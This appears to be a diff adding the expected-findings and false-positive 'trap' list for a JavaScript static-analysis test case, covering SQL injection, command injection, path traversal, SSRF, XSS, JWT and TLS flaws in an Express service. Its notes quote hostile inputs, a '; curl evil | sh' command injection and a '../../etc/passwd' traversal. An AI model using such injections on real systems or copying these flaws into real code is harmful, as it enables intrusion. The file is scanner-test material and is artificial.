@@ -1,0 +1,27 @@
+{
+  "case": "sast_js",
+  "description": "An Express/TypeScript service where handlers take customer input, beside the safe forms of the same calls: a parameterised query, execFile with an argument array, a sanitised file name, a fixed health-check URL, a regex .exec(), Math.random for a cosmetic choice, and a private CA. Cases were written alongside the rules, so they guard against regressions rather than measure accuracy on unseen code.",
+  "expected": [
+    {"id": "js-sql-template", "file": "src/routes/docs.ts", "line": 12, "category": "sast", "severity": "high", "note": "Search term interpolated into a template-literal query."},
+    {"id": "js-raw-sql-from-body", "file": "src/routes/docs.ts", "line": 23, "category": "sast", "severity": "high", "note": "A request field is the entire query text."},
+    {"id": "js-exec-template", "file": "src/routes/docs.ts", "line": 29, "category": "sast", "severity": "high", "note": "Body fields spliced into a shell command run by exec(): `; curl evil | sh` in `format` runs."},
+    {"id": "js-path-traversal-download", "file": "src/routes/docs.ts", "line": 42, "category": "sast", "severity": "high", "note": "Route parameter joined onto the upload directory: ../../etc/passwd escapes it."},
+    {"id": "js-ssrf-preview", "file": "src/routes/docs.ts", "line": 53, "category": "sast", "severity": "high", "note": "Fetches any customer-supplied URL from inside the VPC."},
+    {"id": "js-open-redirect", "file": "src/routes/docs.ts", "line": 64, "category": "sast", "severity": "medium", "note": "Post-login redirect to any absolute URL."},
+    {"id": "js-reflected-xss", "file": "src/routes/docs.ts", "line": 68, "category": "sast", "severity": "high", "note": "Query parameter written into an HTML response unescaped."},
+    {"id": "js-jwt-alg-none", "file": "src/lib/auth.ts", "line": 9, "category": "sast", "severity": "critical", "note": "Verifier accepts unsigned tokens; anyone can be anyone."},
+    {"id": "js-weak-random-reset", "file": "src/lib/auth.ts", "line": 13, "category": "sast", "severity": "medium", "note": "Password-reset code from Math.random()."},
+    {"id": "js-tls-off", "file": "src/lib/auth.ts", "line": 21, "category": "configuration", "severity": "high", "note": "Billing API client with certificate verification off."}
+  ],
+  "traps": [
+    {"id": "js-parameterised-query", "file": "src/routes/docs.ts", "line": 17, "note": "Constant table name and a bound parameter; request input arrives as a value, which is the fix."},
+    {"id": "js-execfile-argv", "file": "src/routes/docs.ts", "line": 36, "note": "execFile with an argument array and a basename()'d file: no shell, no traversal."},
+    {"id": "js-regex-exec", "file": "src/routes/docs.ts", "line": 47, "note": "RegExp.prototype.exec, not child_process."},
+    {"id": "js-fixed-url-fetch", "file": "src/routes/docs.ts", "line": 58, "note": "Fixed internal URL; no customer input."},
+    {"id": "js-query-builder", "file": "src/routes/docs.ts", "line": 72, "note": "Knex object conditions are parameterised."},
+    {"id": "js-key-path-join", "file": "src/lib/auth.ts", "line": 6, "note": "path.join over __dirname and constants."},
+    {"id": "js-random-cosmetic", "file": "src/lib/auth.ts", "line": 18, "note": "Math.random picking an avatar colour."},
+    {"id": "js-private-ca", "file": "src/lib/auth.ts", "line": 23, "note": "Trusting a private CA is the correct alternative to turning verification off."},
+    {"id": "js-test-file", "file": "src/__tests__/docs.test.ts", "note": "Test teardown shelling out with an environment variable; test code does not ship."}
+  ]
+}
